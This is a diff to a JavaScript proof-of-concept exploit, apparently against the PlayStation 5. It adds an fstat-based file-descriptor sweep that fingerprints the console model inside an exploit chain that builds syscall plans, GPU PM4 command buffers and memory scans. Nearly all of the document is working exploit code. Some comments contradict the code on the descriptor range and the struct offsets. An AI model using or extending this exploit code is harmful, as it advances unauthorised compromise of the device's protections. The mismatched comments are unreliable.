@@ -423,6 +423,8 @@ function poc_prepare() {
   q.pm4R = p1410M(0x40);
   q.msg = p1410M(0x200);
   q.reply = p1410M(0x400);
+  // Console detector: 16 stat slots (0x80 = sizeof ino64 struct stat) fstat'd in R0. p1410M zeroes it.
+  q.statBuf = p1410M(0x800);
   q.opt = p1410M(0x10);
   q.ts = p1410M(0x10);
   q.out1 = p1410M(0x10);
@@ -643,6 +645,10 @@ function poc_run() {
       p1410S(97, [17, 3, 0], 'rtm_socket'),
       p1410E(),
     ];
+    // Console detector (read-only): fstat fds 0..23 into statBuf. See probe757 for notes.
+    if (globalThis.CONSOLE_DETECT !== false) {
+      for (let fd = 0; fd <= 15; fd++) plan.push(p1410S(189, [fd, q.statBuf + fd * 0x80], 'fst' + fd));
+    }
     q.ridx = {}; plan.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return plan;
   }
@@ -1337,6 +1343,34 @@ function poc_done() {
     try { const c = p1410Scan(P1410_DST, P1410_PAGES); patN = c.pat; ctl = (c.pat === P1410_VPLEN / 8) ? 1 : 0; } catch (e) {}
     const err = p1410ReadErrno(v, q);
     p1410Sync('P1410B', `mmP=0x${(mmP >>> 0).toString(16)}|mmD=0x${(mmD >>> 0).toString(16)}|mmC=0x${(mmC >>> 0).toString(16)}|mmS=0x${(mmS >>> 0).toString(16)}|zero=${zD},${zC},${zS}|ml=${ml}|wc=${wc}|rc=${rc}|sub=${sub}|slp=${sl}|pat=${patN}|ctl=${ctl}|firstDup=${q.firstDup}|err=${err}`);
+    // Console nativity detector (log-only; CONSOLE_DETECT=false disables). fstat sweep fingerprints
+    // fd identity; appcache/localStorage triple = regular files (one -shm=32768B) among char/socket
+    // baseline => removable (slim-transient) at fD=17; absent => native fat. st_mode@24, st_size@96.
+    if (globalThis.CONSOLE_DETECT !== false && !q.consoleDetected) {
+      q.consoleDetected = true;
+      const fdp = q.firstDup, gc = q.gcFd, shm = q.shmFd, gap = (shm > gc + 1) ? 1 : 0;
+      const T = { 0x1000: 'p', 0x2000: 'c', 0x4000: 'd', 0x6000: 'b', 0x8000: 'r', 0xa000: 'l', 0xc000: 's' };
+      let prof = '', reg = [], baseReg = 0, baseShm32 = false;
+      try {
+        const all = read_buffer(q.statBuf, 0x800);
+        for (let fd = 0; fd <= 15; fd++) {
+          // PS5 fstat(189) = freebsd11 stat: st_mode@8, st_size@0x48 (per fd_paths.js).
+          const o = fd * 0x80, mode = all[o + 8] | (all[o + 9] << 8);
+          if (mode === 0) { prof += '.'; continue; }
+          const ifmt = mode & 0xf000; prof += (T[ifmt] || '?');
+          if (ifmt === 0x8000) {
+            let sz = 0; for (let i = 0; i < 6; i++) sz += all[o + 0x48 + i] * Math.pow(256, i);
+            reg.push(fd + ':' + sz);
+            if (fd < gc) { baseReg++; if (sz === 32768) baseShm32 = true; }  // probe shm/xfer/shm2 sit >= gc
+          }
+        }
+      } catch (e) { prof = 'err'; }
+      let verdict;
+      if (fdp === 14) verdict = 'slim';
+      else if (fdp === 17) verdict = baseShm32 ? 'slim-transient' : (baseReg >= 3 ? 'maybe-slim' : 'fat');
+      else verdict = fdp > 0 ? 'unknown' : 'na';
+      p1410Sync('CONSOLE_DETECT', `verdict=${verdict}|firstDup=${fdp}|gc=${gc}|gap=${gap}|baseReg=${baseReg}|reg=${reg.join(',')}|prof=${prof}`);
+    }
     if (mmP !== P1410_P || mmD !== P1410_DST || mmC !== P1410_CMD || mmS !== P1410_SRC || zD !== P1410_DST_LEN || zC !== P1410_SZ || zS !== P1410_SZ || ml !== 0 || wc !== P1410_PAGES * 0x1c || rc !== P1410_PAGES * 0x1c || sub !== 0 || sl !== 0 || !ctl || q.firstDup < 0) q.stop = true;
     if (!q.stop) p1410BuildReadPm4(q.pm4, P1410_P, P1410_DST + P1410_VPLEN);
     return false;
